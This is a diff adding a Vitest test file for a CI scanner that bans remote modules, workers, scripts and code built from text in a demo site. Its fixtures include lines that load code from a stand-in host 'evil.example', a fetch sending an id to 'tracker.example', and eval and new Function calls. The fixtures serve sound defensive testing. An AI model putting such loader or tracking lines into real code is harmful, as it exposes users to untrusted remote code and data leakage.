@@ -1,0 +1,91 @@
+// The remote-code policy (issue #70): no module, worker or script from another host, no code made from text, and only
+// allowlisted hosts in the code the site serves (scripts/check_remote_code.mjs). The first test is the CI check over demo/;
+// the others show what each rule catches, including the exact lines that loaded fzstd, Pyodide and clipper-lib from a CDN
+// before #70.
+import { describe, expect, it } from 'vitest';
+import { ALLOWED_HOSTS, scanText, scanTree, servedFiles, stripComments } from '../../../scripts/check_remote_code.mjs';
+
+const rules = (file: string, text: string) => scanText(file, text).map((f) => f.rule);
+
+describe('demo/ serves no remote code', () => {
+  it('has no findings (this is the CI check)', () => {
+    const files = servedFiles();
+    expect(files).toEqual(
+      expect.arrayContaining(['demo/index.html', 'demo/ng-hook.js', 'demo/zarr.js', 'demo/nd/nd-seg.js', 'demo/sw.js']),
+    );
+    expect(files).toEqual(expect.arrayContaining(['demo/vendor/fzstd.js', 'demo/vendor/clipper.js', 'demo/vendor/runtime.js']));
+    expect(files.some((f) => f.startsWith('demo/test/'))).toBe(false);
+    expect(scanTree()).toEqual([]);
+  });
+  it('allows no CDN host', () => {
+    for (const h of Object.keys(ALLOWED_HOSTS)) expect(h).not.toMatch(/jsdelivr|unpkg|cdnjs|esm\.sh|skypack|googleapis|cloudflare/);
+  });
+});
+
+describe('the rules', () => {
+  it('catch the lines that loaded third-party code from a CDN before #70', () => {
+    expect(rules('demo/zarr.js', "import * as fz from 'https://cdn.jsdelivr.net/npm/fzstd@0.1.1/esm/index.mjs';")).toEqual([
+      'remote module',
+      'host not allowed: cdn.jsdelivr.net',
+    ]);
+    expect(rules('demo/ng-hook.js', "const PYO = 'https://cdn.jsdelivr.net/pyodide/v314.0.8/full/';")).toEqual([
+      'host not allowed: cdn.jsdelivr.net',
+    ]);
+    expect(rules('demo/nd/nd-seg.js', "const m = { exports: {} }; new Function('module', 'exports', src)(m, m.exports);")).toEqual([
+      'code from text',
+    ]);
+  });
+  it('catch every way of loading a module, worker or script from another host', () => {
+    const js = [
+      "import x from '//evil.example/x.js';",
+      "export { y } from 'https://evil.example/y.js';",
+      "import 'https://evil.example/side-effect.js';",
+      'const m = await import(`https://evil.example/m.js`);',
+      "importScripts('https://evil.example/w.js');",
+      "new Worker('https://evil.example/w.js', { type: 'module' });",
+      "new SharedWorker('//evil.example/s.js');",
+    ];
+    for (const line of js)
+      expect(rules('demo/a.js', line), line).toContain(
+        line.includes('Worker') ? 'remote worker' : line.includes('importScripts') ? 'remote script' : 'remote module',
+      );
+    expect(rules('demo/index.html', '<script type="module" src="https://evil.example/a.js"></script>')).toContain('remote script');
+    expect(rules('demo/index.html', '<link rel="modulepreload" href="//evil.example/a.js">')).toContain('remote stylesheet or module');
+    expect(rules('demo/index.html', '<script type="module">import a from "https://evil.example/a.js";</script>')).toContain(
+      'remote module',
+    );
+  });
+  it('catch code made from text', () => {
+    expect(rules('demo/a.js', 'const f = eval(text);')).toEqual(['code from text']);
+    expect(rules('demo/a.js', "setTimeout('run()', 10);")).toEqual(['code from text']);
+    expect(rules('demo/a.js', 'const g = new  Function("return 1");')).toEqual(['code from text']);
+  });
+  it('catch a host that is not allowlisted, or computed, wherever the URL is used', () => {
+    expect(rules('demo/a.js', "fetch('https://tracker.example/pixel?u=' + id);")).toEqual(['host not allowed: tracker.example']);
+    expect(rules('demo/a.js', 'const u = `https://${host}/x`;')).toEqual(['host not allowed: (computed)']);
+  });
+  it('allow relative and same-site modules, allowlisted data hosts, look-alike names, and URLs in comments', () => {
+    const ok = [
+      "import * as fz from './vendor/fzstd.js';",
+      "const m = await import('../vendor/clipper.js');",
+      "const S3 = 'https://dandiarchive.s3.amazonaws.com/zarr/';",
+      "const HF = 'https://huggingface.co/datasets/';",
+      '// was: https://cdn.jsdelivr.net/npm/fzstd@0.1.1/esm/index.mjs',
+      '/* new Function(...) used to run clipper.js; eval( */',
+      'const x = retrieval(1); obj.eval(2); const evaluate = 3;',
+      'setTimeout(() => run(), 10);',
+    ];
+    for (const line of ok) expect(rules('demo/a.js', line), line).toEqual([]);
+    expect(
+      rules(
+        'demo/index.html',
+        '<!-- <script src="https://cdn.example/a.js"></script> --><a href="https://github.com/sensein/allineate">source</a>',
+      ),
+    ).toEqual([]);
+  });
+  it('keep line numbers when comments are blanked', () => {
+    const text = "// one\n/* two\nthree */\nimport x from 'https://evil.example/x.js';\n";
+    expect(stripComments(text).split('\n')).toHaveLength(text.split('\n').length);
+    expect(scanText('demo/a.js', text)[0]).toMatchObject({ line: 4, rule: 'remote module' });
+  });
+});
